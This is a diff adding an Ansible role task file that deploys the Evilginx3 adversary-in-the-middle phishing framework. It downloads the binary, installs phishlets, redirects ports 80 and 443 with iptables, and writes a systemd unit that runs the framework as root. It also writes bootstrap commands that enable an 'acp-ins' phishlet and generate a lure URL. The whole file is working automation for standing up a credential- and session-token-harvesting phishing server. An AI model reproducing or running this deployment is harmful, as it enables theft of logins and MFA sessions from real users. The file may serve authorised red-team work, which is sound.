@@ -1,0 +1,107 @@
+---
+- name: Install dependencies
+  ansible.builtin.apt:
+    name:
+      - unzip
+      - curl
+      - iptables
+    state: present
+    update_cache: true
+
+- name: Create install and phishlets directories
+  ansible.builtin.file:
+    path: "{{ item }}"
+    state: directory
+    mode: "0755"
+  loop:
+    - "{{ evilginx_install_dir }}"
+    - "{{ evilginx_phishlets_dir }}"
+
+- name: Download Evilginx {{ evilginx_version }}
+  ansible.builtin.get_url:
+    url: "https://github.com/kgretzky/evilginx2/releases/download/v{{ evilginx_version }}/evilginx_{{ evilginx_version }}_{{ evilginx_arch }}.zip"
+    dest: "/tmp/evilginx.zip"
+    mode: "0644"
+
+- name: Extract Evilginx binary
+  ansible.builtin.unarchive:
+    src: "/tmp/evilginx.zip"
+    dest: "{{ evilginx_install_dir }}"
+    remote_src: true
+
+- name: Symlink evilginx binary to PATH
+  ansible.builtin.file:
+    src: "{{ evilginx_install_dir }}/evilginx3"
+    dest: /usr/local/bin/evilginx3
+    state: link
+    force: true
+
+- name: Copy phishlets from controller
+  ansible.builtin.copy:
+    src: "{{ evilginx_phishlets_src }}/"
+    dest: "{{ evilginx_phishlets_dir }}/"
+    mode: "0644"
+
+# Evilginx binds to port 443 and 80 — redirect those ports to
+# unprivileged ports so it can run without root after initial setup.
+- name: Allow Evilginx to bind port 443 without root (iptables redirect)
+  ansible.builtin.iptables:
+    table: nat
+    chain: PREROUTING
+    protocol: tcp
+    destination_port: "443"
+    jump: REDIRECT
+    to_ports: "8443"
+    state: present
+
+- name: Allow Evilginx to bind port 80 without root (iptables redirect)
+  ansible.builtin.iptables:
+    table: nat
+    chain: PREROUTING
+    protocol: tcp
+    destination_port: "80"
+    jump: REDIRECT
+    to_ports: "8080"
+    state: present
+
+# Write a starter config so the operator doesn't have to type it interactively
+- name: Write Evilginx bootstrap config
+  ansible.builtin.copy:
+    dest: "{{ evilginx_install_dir }}/bootstrap.txt"
+    mode: "0644"
+    content: |
+      # Paste these commands into the evilginx3 shell on first run:
+      : config domain {{ evilginx_domain }}
+      : config ipv4 {{ evilginx_ipv4 }}
+      : config redirect_url {{ evilginx_redirect_url }}
+      : phishlets hostname acp-ins {{ evilginx_domain }}
+      : phishlets enable acp-ins
+      : lures create acp-ins
+      : lures get-url 0
+
+- name: Write systemd unit for Evilginx (developer mode, no DNS)
+  ansible.builtin.copy:
+    dest: /etc/systemd/system/evilginx3.service
+    mode: "0644"
+    content: |
+      [Unit]
+      Description=Evilginx3 MITM Phishing Framework
+      After=network.target
+
+      [Service]
+      Type=simple
+      User=root
+      ExecStart={{ evilginx_install_dir }}/evilginx3 \
+        -p {{ evilginx_phishlets_dir }} \
+        -developer
+      Restart=on-failure
+      RestartSec=5
+
+      [Install]
+      WantedBy=multi-user.target
+
+- name: Enable Evilginx service (does not start automatically — operator starts manually)
+  ansible.builtin.systemd:
+    name: evilginx3
+    enabled: true
+    daemon_reload: true
